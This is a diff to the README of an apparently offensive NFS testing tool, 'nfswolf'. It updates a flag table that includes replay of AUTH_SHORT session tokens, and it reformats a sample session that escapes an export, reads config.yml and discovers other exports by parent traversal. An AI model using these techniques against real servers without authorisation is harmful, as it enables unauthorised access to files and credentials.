@@ -44,7 +44,7 @@ Target formats (same across every subcommand):
 | Flag | Description |
 |------|-------------|
 | `--short-token HEX` | AUTH_SHORT session token (replays server-issued opaque credential instead of AUTH_SYS) |
-| `--auth-dh-netname NAME` | AUTH_DH network name (e.g. `unix.0@domain`); requires `--auth-dh-pubkey`; Solaris/Illumos only |
+| `--auth-dh-netname NAME` | AUTH_DH network name (e.g. `unix.0@domain`); requires `--auth-dh-pubkey` and a build with the `auth-dh` feature; Solaris/Illumos only |
 | `--auth-dh-pubkey HEX` | Server's DH public key (48 hex chars = 192 bits) |
 
 ### Global options (apply to all subcommands)
@@ -149,11 +149,12 @@ nfswolf@10.0.0.1:/ uid=1000 gid=1000 [v4]>
     [+] Connected to 10.0.0.5 as uid=1000 gid=1000   --   type 'help' for commands
 
     nfswolf@10.0.0.5:/ uid=1000 gid=1000> ls
-    mode        uid       gid          size  mtime                name
+    mode             uid       gid          size  mtime                name
     ---------------------------------------------------------------------------
-    drwxr-xr-x        0        0        4096  2025-06-01 10:00  .
-    drwxr-xr-x       33       33        4096  2025-07-15 14:30  webapp
-    -rw-r--r--         0        0        1847  2025-05-20 11:00  config.yml
+    drwxr-xr-x         0         0          4096  2025-06-01 10:00:00  .
+    drwxr-xr-x         0         0          4096  2025-06-01 10:00:00  ..
+    drwxr-xr-x        33        33          4096  2025-07-15 14:30:12  webapp
+    -rw-r--r--         0         0          1847  2025-05-20 11:00:45  config.yml
 
     nfswolf@10.0.0.5:/ uid=1000 gid=1000> cat config.yml
     database:
@@ -184,10 +185,13 @@ nfswolf@10.0.0.1:/ uid=1000 gid=1000 [v4]>
     nfswolf@10.0.0.5:/ [escaped] uid=1000 gid=1000> exports
     Discovering reachable exports via parent traversal...
     Reached top: / (depth 2)
+
       [+]  /srv/nfs                                  12 entries  uid=0  mode=0755
       [+]  /home                                      3 entries  uid=0  mode=0755
-      [!]  /var/backups                               access denied
+      [!]  /var/backups                             access denied
+
     3 directories discovered
+      traversed 2 levels via LOOKUPP (F-2.12)
 
     nfswolf@10.0.0.5:/ [escaped] uid=1000 gid=1000> exit
     ```
